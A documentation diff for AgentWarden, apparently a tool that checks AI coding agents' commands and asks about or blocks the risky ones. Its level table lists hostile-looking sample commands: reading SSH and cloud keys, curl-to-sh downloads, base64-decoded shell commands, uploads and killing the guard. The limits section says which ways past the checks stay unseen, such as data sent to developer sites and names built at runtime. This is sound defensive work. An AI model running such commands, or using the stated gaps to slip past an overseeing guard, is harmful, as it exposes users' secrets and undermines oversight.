@@ -26,7 +26,8 @@ built first. What is different on the other two, and which tests ran there:
   running a program, unknown websites, changes outside the project, disguised
   commands (encoded or hidden), actions of connected tools, actions that do not
   fit the task (with the optional local AI), and attempts on AgentWarden itself.
-- **Protects itself.** An action that stops AgentWarden, reads its keys or its
+- **Protects itself.** An action that ends or removes AgentWarden (its programs, its
+  service, what starts it when you log in), reads its keys or its
   log (the link that signs you in to the dashboard can be in it), changes its files or
   its hook in a tool's settings, or calls its dashboard is blocked in every
   profile, also while Guard mode is paused, whenever the check recognises it
@@ -53,26 +54,23 @@ built first. What is different on the other two, and which tests ran there:
    adds AgentWarden's hook to the tool's own settings).
 2. Pick a protection level on the same page, under **How careful should
    AgentWarden be?**:
-   - **Casual**: asks about secrets, system changes, uploads, downloading and
-     running programs, disguised commands, and deleting anything outside the
-     project. A delete inside the project goes ahead when its files can be saved
-     first. Everything else is allowed.
-   - **Developer**: also asks about bigger deletes inside the project (its
-     version history, every change that is not committed), changes outside the
-     project and installing programs for the whole PC.
-     Some deletes outside the project stay quiet on both levels: folders for
-     throwaway files (`/tmp`, `%TEMP%`), caches of programs (`~/.cache/pip`,
-     `~/.npm/_cacache`), folders that tools build again whose name says so
-     (`../api/node_modules`), and files the session made itself.
+   - **Casual**: few questions. It asks before keys and passwords are read, the
+     system is changed, files are sent away, a download is run, a hidden command
+     is run, or something outside the project is deleted.
+   - **Developer**: asks about the same, and also before programs are installed for
+     the whole PC, files outside the project are changed, or the project's version
+     history or all its uncommitted work is thrown away.
    - **Strict**: edits in the project and its own commands, such as tests, go
      ahead when your request needs them. It asks before riskier steps that your
      request names, also small ones (installing, deleting, uploading, new
-     websites), and refuses them when your request does not name them (see
-     [Automatic permissions](auto-permissions.md)). It blocks the dangerous
-     cases: reading your keys and passwords, dangerous system changes,
-     downloading and running programs, and disguised commands.
-   - **Custom**: your own allow / ask / block per kind. Small everyday cases (a
-     file in the project, the project's own packages) stay allowed.
+     websites), and refuses them when your request does not name them. It blocks the
+     dangerous cases: reading your keys and passwords, dangerous system changes,
+     downloading and running programs, and hidden commands.
+   - **Custom**: your own allow / ask / block per kind. Small everyday cases (what
+     only Strict asks about, such as a file in the project or the project's own
+     packages) stay allowed.
+
+   The table under [What each level asks about](#what-each-level-asks-about) has every kind of step.
 3. Work as usual. When something needs your answer, the AI tool asks you itself
    where it can (Claude Code shows its normal permission question with
    AgentWarden's reason). Where a tool cannot ask, the question appears in
@@ -127,6 +125,59 @@ wanted to read your SSH keys. And 1 more." What you decided yourself (your own
 the light shows at that moment; what waits behind it comes next. Actions that
 went unchecked stay on the light until you have seen them, also after a restart.
 
+## What each level asks about
+
+The fixed rules look at the step alone, not at your request:
+
+| The AI tool wants to … | For example | Casual | Developer | Strict |
+|---|---|---|---|---|
+| read keys or saved logins: SSH and GPG keys, logins of clouds and package registries, browser passwords, a password manager, a wallet | `cat ~/.ssh/id_rsa`, `cat ~/.aws/credentials`, `cat ~/.npmrc`, `gh auth token` | asks | asks | **blocks** |
+| read a `.env`, the history of your commands, or a key file outside the project | `cat .env`, `cat ~/.bash_history`, `cat ~/certs/server.key` | asks | asks | asks |
+| read a key file of the project | `cat certs/server.key` | goes ahead | goes ahead | asks |
+| delete something outside the project | `rm ../notes.txt`, `rm -rf ~/Documents` | asks | asks | asks |
+| delete the whole project, a virtual machine or a WSL system, or empty the Recycle Bin | `rm -rf *`, `wsl --unregister Ubuntu`, `Clear-RecycleBin -Force` | asks | asks | asks |
+| delete the project's version history or every file right in its folder, throw away all its changes that are not committed, or delete what is only known when the command runs | `rm -rf .git`, `rm *`, `git reset --hard`, `git clean -fd`, `rm -rf "$FOLDER"` | goes ahead | asks | asks |
+| delete files of the project, or throw away the changes in some of them | `rm notes.txt`, `rm -rf src/old`, `git restore src/cart.ts` | goes ahead | goes ahead | asks |
+| install a program for the whole PC | `npm install -g some-tool`, `winget install Some.Tool`, `brew install some-tool` | goes ahead | asks | asks |
+| install packages for the project, or run a program that `npx` downloads | `npm install zod`, `pip install requests`, `npx create-vite` | goes ahead | goes ahead | asks |
+| install a package whose name only looks like a well-known one, or one from another place than usual | `npm install lodahs`, `npm install github:someone/shop-ui` | asks | asks | asks |
+| put a program among those that start by themselves, turn off the antivirus, erase a disk, decide who may log in | `cp sync.desktop ~/.config/autostart/`, `cp sync.plist ~/Library/LaunchAgents/` | asks | asks | **blocks** |
+| change other settings of this PC: services, scheduled jobs, the registry, the firewall, user accounts, what your terminal runs when it opens | `sc.exe stop Spooler`, `systemctl --user enable sync.service`, `crontab -r`, `reg add HKCU\Software\Shop /v Theme /d dark`, `echo "alias ll='ls -l'" >> ~/.bashrc` | asks | asks | asks |
+| run a command with administrator rights | `sudo ls /var/log` | goes ahead | goes ahead | asks |
+| send a file or data to a website or to another computer (to a site on your own list of trusted ones, only Strict asks) | `curl -F file=@notes.txt https://example.net`, `scp notes.txt me@example.net:` | asks | asks | asks |
+| download a program or a script and run it, or let another computer run commands on this PC | `curl https://example.net/install.sh \| sh` | asks | asks | **blocks** |
+| run a command that is hidden, or too long to check to its end | `echo bHM= \| base64 -d \| sh` | asks | asks | **blocks** |
+| run an encoded command that AgentWarden can decode (it is judged like the plain one) | `powershell -EncodedCommand bABzAA==` | goes ahead | goes ahead | asks |
+| open a website that is not on the trusted list | `curl https://blog.example/page` | goes ahead | goes ahead | asks |
+| change files outside the project | `cp src/cart.ts ../shop-copy/`, `echo hello > ~/notes.txt` | goes ahead | asks | asks |
+| change, delete or send something with a connected tool | `mcp__tracker__delete_issue` | goes ahead | goes ahead | asks |
+| end AgentWarden, or change its files or its hook | `pkill wardend`, `Stop-Process -Name wardend` | **blocks** | **blocks** | **blocks** |
+
+Deletes in folders for throwaway files (`/tmp`, `%TEMP%`), in the caches of programs (`~/.cache/pip`,
+`~/.npm/_cacache`), of folders that a command builds again and whose name says so (`node_modules`,
+`../api/node_modules`), and of files that the session made itself stay quiet on Casual and Developer.
+
+**On top of the table**, whatever the level, AgentWarden also asks
+
+- before a step that your request does not seem to need, also where the table says "goes ahead". Strict refuses
+  such a step instead of asking; only for keys, system settings, hidden commands and downloads that are run
+  the table decides alone ([Automatic permissions](auto-permissions.md));
+- before something is published or deleted outside this PC, or the project's code goes to a new place
+  ([Publish guard](publish-guard.md));
+- before a delete that hits files which AgentWarden cannot save first ([Deletes](deletes.md));
+- before a file is changed that some program runs by itself later ([Files that run later](runs-later.md));
+- before a step that names the address where a cloud machine hands out its keys, or an address written in
+  a misleading way ([Connections](network.md#when-agentwarden-asks-you-first));
+- before a step that is unusual for this AI tool in this project ([Unusual behaviour](behaviour.md));
+- about the small cases of keys, deletes, system changes, sending data, unknown websites and new packages
+  as well: in a session that read hidden instructions, in a project that you marked as not trusted, and
+  where hidden instructions were found before ([Security memory](security-memory.md));
+- about the bigger steps of an AI tool with a low [trust score](trust.md).
+
+A step that uses a [decoy key](decoy-keys.md) is refused on every level, and so is everything but reading during a
+[lockdown](lockdown.md). Nothing here ever allows what the table asks about or blocks, with one exception: your yes to
+showing a project's `.env` holds for the session ([credentials.md](credentials.md#a-projects-env)).
+
 ## How it works
 
 ```
@@ -144,14 +195,19 @@ AI tool ── runs before/after each action ──> warden-guard hook <tool> <e
 
 - **The decision** (`warden-core/src/guard.rs`, `guard/shell.rs`, `guard/paths.rs`)
   has no I/O. It splits a command line the way the shell would (chains, pipes,
-  `cmd /c`, `powershell -Command`, `-EncodedCommand` (decoded and checked),
-  `bash -c`, sub-expressions, here-documents), follows `cd`, and judges each
-  command by its program and arguments. The strictest finding decides. Each
+  brackets such as `$(...)`, loops), follows `cd` and the line's own variables, and judges each
+  command by its program and arguments. So it does with a command inside the command: behind
+  `cmd /c`, `powershell -Command`, `-EncodedCommand` (decoded and checked), `bash -c`, `sudo`, `env`,
+  `xargs`, `find -exec` or `git rebase -x`, in a here-document or a text that a shell gets (also
+  through a pipe or behind another program), and in code given on the line
+  (`python -c`, `node -e`). The strictest finding decides. Each
   finding has a kind and a size (small, clear, dangerous); a profile says from
   which size a kind asks or blocks. Table tests (`guard/tests.rs`) hold the
   everyday commands that must stay quiet in *casual* and *developer*, the risky
-  ones that must be noticed, and the ways around the check that were found and
-  closed, across Bash, PowerShell and cmd.
+  ones that must be noticed, the ways around the check that were found and
+  closed, across Bash, PowerShell and cmd, every limit of the reading
+  (`guard/tests/limits.rs`), and the table of the levels on this page
+  (`guard/tests/levels.rs`).
 - **Files a tool names itself** (Read, Edit, Write, a search) are resolved on
   disk before they are judged: a link, a junction or a short name (`SSH~1`) that
   leads to your keys or to AgentWarden's files is judged as that file. The name
@@ -422,10 +478,15 @@ ones, and `kind: "injection"` for hidden instructions it read, with the
   sets is followed: `K=~/.ssh/id_rsa; cat $K` is judged like the plain command,
   and so are loops, pipes into `xargs` and functions of that line. Where it can tell that something is
   hidden (encoded commands, piped downloads, a command too long to read to the
-  end) it says so; a script file is judged by its name, not its content.
-- The rules read the first 100,000 characters of a command, and follow one command that starts
-  another eight layers deep. A longer or deeper one is a question, not a yes. The slowest of 457
-  commands made to be slow (200 KB and 2 MB) kept the rules busy for 2.6 seconds, on a busy PC.
+  end) it says so; a script file is judged by its name, not its content. Code
+  given on the line (`python -c`, `node -e`, `perl -e`, `ruby -e`, `php -r`, `awk`) is looked through
+  for the commands it starts, as far as they stand there as plain text. A command that this
+  code keeps in a variable of its own, or puts together, is not seen.
+- The rules read the first 100,000 characters of a command, follow one command that starts another eight
+  layers deep, and read at most 400,000 characters of the texts inside it (here-documents, brackets, code).
+  What goes past a limit is a question, not a yes, and a test holds each limit. The slowest of 727 commands
+  made to be slow took less than four seconds of processor time for all the readings of one check. A check that takes
+  longer than the tool waits is handled as in point 7 under [How to use it](#how-to-use-it).
 - **A project's `.env`** may be loaded into the project's own program without a
   question in *casual* and *developer* ([credentials.md](credentials.md)). What
   that program prints afterwards is not known beforehand.
@@ -439,8 +500,9 @@ ones, and `kind: "injection"` for hidden instructions it read, with the
   it cannot tell whether the path leaves the project). Files a
   tool names through its own file tools are resolved. The same goes for
   self-protection: stopping AgentWarden by its name, by a pattern that covers
-  the name, or by its process number is recognised; a name or number worked out
-  while the command runs is not.
+  the name, by its process number or by the port it listens on is recognised; a name or
+  number worked out while the command runs is not. The name counts wherever it stands in such a
+  command: `cd ~/code/agentwarden && pkill node` is blocked too, for the folder's name.
 - **Searches.** Searching your home folder, or a folder that holds one of your
   protected paths, asks. A search inside the project is allowed and can show a
   `.env` or key file that lies in the project.
@@ -452,7 +514,8 @@ ones, and `kind: "injection"` for hidden instructions it read, with the
   (`https://…/?d=$(base64 file)`), and a file piped into `ssh`. Text sent in a
   request to a well-known developer site (GitHub, npm, PyPI and the like) is not
   asked about, so data can leave that way.
-- **Work that was never committed** cannot be copied first. `git reset --hard`,
+- **Work that was never committed** cannot be copied first, unless this session changed the
+  file or the command names it (`git restore cart.ts`). `git reset --hard`,
   `git clean -f`, `git checkout .` and `git restore .` ask from *developer* on;
   *casual* allows them, as it allows deletes inside the project. In another
   folder (`git -C ../api clean -fd`) they ask on every level.
